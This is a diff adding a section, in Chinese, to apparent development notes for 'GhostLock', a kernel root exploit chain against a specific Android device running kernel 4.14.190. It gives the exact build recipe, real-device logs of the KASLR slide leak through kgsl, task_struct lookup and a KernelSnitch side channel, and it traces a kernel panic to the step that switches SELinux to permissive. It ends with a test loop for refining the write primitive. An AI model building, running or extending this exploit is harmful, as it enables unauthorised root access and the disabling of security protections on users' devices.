@@ -75,3 +75,51 @@ workqueue 执行完会 `list_del_init(&work->entry)` ⇒ **`work.entry.next/prev
   需确认），或用页内下一个对象；
 - 最坏情况退回到用 `dma_fence` 对象（`kgslD` 已给地址）作落点，但它 `+0` 不是 0，
   需要 `lock = fence + 8` 之类的偏移试验。
+
+## 6. 仓库里真正的 exploit 已经能在设备上跑（2026-12-14 14:03）
+
+### 构建配方（没有 Makefile，实测可行）
+
+```bash
+CC=$NDK/toolchains/llvm/prebuilt/linux-x86_64/bin/aarch64-linux-android30-clang
+# 1) devices/offsets.h 里引用了 9 个仓库中不存在的设备头，先删掉
+# 2) core/target.h 是 k419 模板，覆盖成设备自己的
+cp devices/sh04l/target.h core/target.h
+# 3) 必须定义 TARGET_CONFIG_H；pipe.c 与 pipe_physrw.c 符号重复，排除旧的
+SRC=$(ls core/*.c | grep -v "/pipe.c$")
+$CC -O2 -DTARGET_CONFIG_H=\"sh04l/target.h\" -I. -Idevices -Icore -o ghostlock $SRC -pthread
+```
+
+注意必须**动态**构建：`miniadb.c` 用 `dlopen`，静态链不起来。
+
+### 真机行为（两次运行一致）
+
+```
+[*] kernel: 4.14.190-perf
+[+] offsets matched: 4.14.190-perf
+[*] init_cred image=ffffff800a62d640 alias=ffffffc0425b5640
+[*] == r5g root PoC ==
+[*] slide=0xc53800000 kaslr_base=0xffffff8c5b880000
+[*] shell task=0xffffffcc89459e00
+[*] [1/4] SELinux -> permissive
+[*]       target=0xffffff8c5e0a1b08 (kaslr_base+0x2821b08)
+[*] current: task=0xffffffcc877d5a00 samples=2272/3744
+[*] kernelsnitch: cpu_count=8 stride=0x380 order=3 collisions=4
+[*] kernelsnitch: hash_size=2048 threads=8 futexes=32768
+[*] baseline 9 ticks ...
+[*]   cand i=115 000000672affe398 t=11798 base=9
+```
+
+然后 **约 5 秒内内核 panic**（`run_gl.sh` 监测：`DEVICE-GONE at 5s`）。
+
+### 这说明什么
+
+- offset 表、slide 泄漏（kgsl）、`task_struct` 寻址、KernelSnitch 全部在生产链里正常工作；
+- 崩溃点在 `[1/4] SELinux -> permissive` 这一步（写入 `selinux_state+1` 附近，
+  `target=0xffffff8c5e0a1b08`）——也就是**写原语**本身，与本文档 §1 的判断一致；
+- 每次 panic 后设备自动重启，`run_gl.sh` 能在 0.5 s 内发现掉线，不用等超时。
+
+### 结论
+
+仓库的链设计是对的，缺的正是 GhostLock 的写原语能否落地。
+用 `run_gl.sh` 可以对照测试任何一次写原语改动：设备掉线即失败，`alive after Ns` 即通过。
